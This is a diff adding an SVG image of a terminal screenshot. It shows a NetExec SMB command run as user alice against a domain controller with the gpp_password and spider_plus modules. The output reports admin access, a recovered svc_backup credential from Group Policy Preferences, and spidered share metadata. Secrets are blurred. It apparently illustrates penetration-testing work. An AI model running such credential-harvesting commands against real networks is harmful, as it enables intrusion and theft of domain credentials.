@@ -1,0 +1,61 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="1446" height="316" viewBox="0 0 1446 316" font-family="'DejaVu Sans Mono',monospace">
+<defs>
+<linearGradient id="bg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#05070b"/><stop offset="1" stop-color="#120b24"/></linearGradient>
+</defs>
+<rect width="1446" height="316" fill="url(#bg)"/>
+<g fill="none" stroke="#8957e5" stroke-width="2">
+<rect x="53" y="63" width="1340" height="210" rx="3" stroke-opacity="0.207"/>
+<rect x="51" y="61" width="1344" height="214" rx="5" stroke-opacity="0.194"/>
+<rect x="49" y="59" width="1348" height="218" rx="7" stroke-opacity="0.179"/>
+<rect x="47" y="57" width="1352" height="222" rx="9" stroke-opacity="0.164"/>
+<rect x="45" y="55" width="1356" height="226" rx="11" stroke-opacity="0.148"/>
+<rect x="43" y="53" width="1360" height="230" rx="13" stroke-opacity="0.132"/>
+<rect x="41" y="51" width="1364" height="234" rx="15" stroke-opacity="0.116"/>
+<rect x="39" y="49" width="1368" height="238" rx="17" stroke-opacity="0.101"/>
+<rect x="37" y="47" width="1372" height="242" rx="19" stroke-opacity="0.086"/>
+<rect x="35" y="45" width="1376" height="246" rx="21" stroke-opacity="0.073"/>
+<rect x="33" y="43" width="1380" height="250" rx="23" stroke-opacity="0.060"/>
+<rect x="31" y="41" width="1384" height="254" rx="25" stroke-opacity="0.049"/>
+<rect x="29" y="39" width="1388" height="258" rx="27" stroke-opacity="0.040"/>
+<rect x="27" y="37" width="1392" height="262" rx="29" stroke-opacity="0.031"/>
+<rect x="25" y="35" width="1396" height="266" rx="31" stroke-opacity="0.024"/>
+<rect x="23" y="33" width="1400" height="270" rx="33" stroke-opacity="0.019"/>
+<rect x="21" y="31" width="1404" height="274" rx="35" stroke-opacity="0.014"/>
+<rect x="19" y="29" width="1408" height="278" rx="37" stroke-opacity="0.010"/>
+<rect x="17" y="27" width="1412" height="282" rx="39" stroke-opacity="0.008"/>
+<rect x="15" y="25" width="1416" height="286" rx="41" stroke-opacity="0.005"/>
+<rect x="13" y="23" width="1420" height="290" rx="43" stroke-opacity="0.004"/>
+<rect x="11" y="21" width="1424" height="294" rx="45" stroke-opacity="0.003"/>
+<rect x="9" y="19" width="1428" height="298" rx="47" stroke-opacity="0.002"/>
+</g>
+<rect x="44" y="44" width="1358" height="228" rx="12" fill="#0d1117"/>
+<path d="M44,78v-22a12,12 0 0 1 12,-12h1334a12,12 0 0 1 12,12v22z" fill="#161b22"/>
+<line x1="44" y1="78" x2="1402" y2="78" stroke="#21262d"/>
+<rect x="44" y="44" width="1358" height="228" rx="12" fill="none" stroke="#30363d" stroke-width="1"/>
+<circle cx="66" cy="61.0" r="6" fill="#f85149"/>
+<circle cx="86" cy="61.0" r="6" fill="#e3b341"/>
+<circle cx="106" cy="61.0" r="6" fill="#56d364"/>
+<text x="134" y="65.5" font-size="12.5" fill="#aab2bc">nxc smb •••••••• -u alice -p ••••••••••• -M gpp_password -M spider_plus</text>
+<text x="74" y="116" font-size="14" xml:space="preserve"><tspan fill="#56d364" font-weight="bold">❯ </tspan><tspan fill="#e6edf3" font-weight="bold">nxc smb </tspan><tspan fill="#c9d1d9">        </tspan><tspan fill="#e6edf3" font-weight="bold"> -u alice -p </tspan><tspan fill="#c9d1d9">           </tspan><tspan fill="#e6edf3" font-weight="bold"> -M gpp_password -M spider_plus</tspan></text>
+<filter id="blur-158.28-116" filterUnits="userSpaceOnUse" x="149.28" y="91" width="85.42" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="158.28" y="116" font-size="14" fill="#c9d1d9" filter="url(#blur-158.28-116)">8b3n6dkx</text>
+<filter id="blur-335.27-116" filterUnits="userSpaceOnUse" x="326.27" y="91" width="110.71" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="335.27" y="116" font-size="14" fill="#c9d1d9" filter="url(#blur-335.27-116)">dkx7m2q9h4w</text>
+<text x="74" y="138" font-size="14" xml:space="preserve"><tspan fill="#58a6ff" font-weight="bold">SMB</tspan><tspan fill="#c9d1d9">                         445    DC01             </tspan><tspan fill="#58a6ff" font-weight="bold">[*]</tspan><tspan fill="#c9d1d9"> Windows Server 2022 Build 20348 x64 (name:DC01) (domain:            ) (</tspan><tspan fill="#56d364" font-weight="bold">signing:True</tspan><tspan fill="#c9d1d9">) (</tspan><tspan fill="#56d364" font-weight="bold">SMBv1:False</tspan><tspan fill="#c9d1d9">)</tspan></text>
+<filter id="blur-175.14-138" filterUnits="userSpaceOnUse" x="166.14" y="113" width="85.42" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="175.14" y="138" font-size="14" fill="#c9d1d9" filter="url(#blur-175.14-138)">3n6dkx7m</text>
+<filter id="blur-1017.94-138" filterUnits="userSpaceOnUse" x="1008.94" y="113" width="119.14" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="1017.94" y="138" font-size="14" fill="#c9d1d9" filter="url(#blur-1017.94-138)">kx7m2q9h4w8b</text>
+<text x="74" y="160" font-size="14" xml:space="preserve"><tspan fill="#58a6ff" font-weight="bold">SMB</tspan><tspan fill="#c9d1d9">                         445    DC01             </tspan><tspan fill="#56d364" font-weight="bold">[+]</tspan><tspan fill="#c9d1d9">             \alice:            </tspan><tspan fill="#e3b341" font-weight="bold">(Pwn3d!)</tspan></text>
+<filter id="blur-175.14-160" filterUnits="userSpaceOnUse" x="166.14" y="135" width="85.42" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="175.14" y="160" font-size="14" fill="#c9d1d9" filter="url(#blur-175.14-160)">3n6dkx7m</text>
+<filter id="blur-545.97-160" filterUnits="userSpaceOnUse" x="536.97" y="135" width="119.14" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="545.97" y="160" font-size="14" fill="#c9d1d9" filter="url(#blur-545.97-160)">4w8b3n6dkx7m</text>
+<filter id="blur-706.1-160" filterUnits="userSpaceOnUse" x="697.1" y="135" width="110.71" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="706.1" y="160" font-size="14" fill="#c9d1d9" filter="url(#blur-706.1-160)">b3n6dkx7m2q</text>
+<text x="74" y="182" font-size="14" xml:space="preserve"><tspan fill="#39c5cf" font-weight="bold">GPP_PASS...</tspan><tspan fill="#c9d1d9">                 445    DC01             </tspan><tspan fill="#56d364" font-weight="bold">[+]</tspan><tspan fill="#c9d1d9"> Found credentials in             /Policies/Machine/Preferences/Groups/Groups.xml</tspan></text>
+<filter id="blur-175.14-182" filterUnits="userSpaceOnUse" x="166.14" y="157" width="85.42" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="175.14" y="182" font-size="14" fill="#c9d1d9" filter="url(#blur-175.14-182)">3n6dkx7m</text>
+<filter id="blur-722.96-182" filterUnits="userSpaceOnUse" x="713.96" y="157" width="119.14" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="722.96" y="182" font-size="14" fill="#c9d1d9" filter="url(#blur-722.96-182)">n6dkx7m2q9h4</text>
+<text x="74" y="204" font-size="14" xml:space="preserve"><tspan fill="#39c5cf" font-weight="bold">GPP_PASS...</tspan><tspan fill="#c9d1d9">                 445    DC01             </tspan><tspan fill="#e3b341" font-weight="bold">Password: </tspan><tspan fill="#c9d1d9">           </tspan></text>
+<filter id="blur-175.14-204" filterUnits="userSpaceOnUse" x="166.14" y="179" width="85.42" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="175.14" y="204" font-size="14" fill="#c9d1d9" filter="url(#blur-175.14-204)">3n6dkx7m</text>
+<filter id="blur-596.54-204" filterUnits="userSpaceOnUse" x="587.54" y="179" width="110.71" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="596.54" y="204" font-size="14" fill="#c9d1d9" filter="url(#blur-596.54-204)">6dkx7m2q9h4</text>
+<text x="74" y="226" font-size="14" xml:space="preserve"><tspan fill="#39c5cf" font-weight="bold">GPP_PASS...</tspan><tspan fill="#c9d1d9">                 445    DC01             </tspan><tspan fill="#e3b341" font-weight="bold">userName: svc_backup</tspan></text>
+<filter id="blur-175.14-226" filterUnits="userSpaceOnUse" x="166.14" y="201" width="85.42" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="175.14" y="226" font-size="14" fill="#c9d1d9" filter="url(#blur-175.14-226)">3n6dkx7m</text>
+<text x="74" y="248" font-size="14" xml:space="preserve"><tspan fill="#39c5cf" font-weight="bold">SPIDER_PLUS</tspan><tspan fill="#c9d1d9">                 445    DC01             </tspan><tspan fill="#56d364" font-weight="bold">[+]</tspan><tspan fill="#c9d1d9"> Saved share-file metadata to &quot;/home/    /.nxc/modules/nxc_spider_plus/        .json&quot;.</tspan></text>
+<filter id="blur-175.14-248" filterUnits="userSpaceOnUse" x="166.14" y="223" width="85.42" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="175.14" y="248" font-size="14" fill="#c9d1d9" filter="url(#blur-175.14-248)">3n6dkx7m</text>
+<filter id="blur-849.38-248" filterUnits="userSpaceOnUse" x="840.38" y="223" width="51.71" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="849.38" y="248" font-size="14" fill="#c9d1d9" filter="url(#blur-849.38-248)">3n6d</text>
+<filter id="blur-1135.93-248" filterUnits="userSpaceOnUse" x="1126.93" y="223" width="85.42" height="40"><feGaussianBlur stdDeviation="3"/></filter><text x="1135.93" y="248" font-size="14" fill="#c9d1d9" filter="url(#blur-1135.93-248)">6dkx7m2q</text>
+</svg>
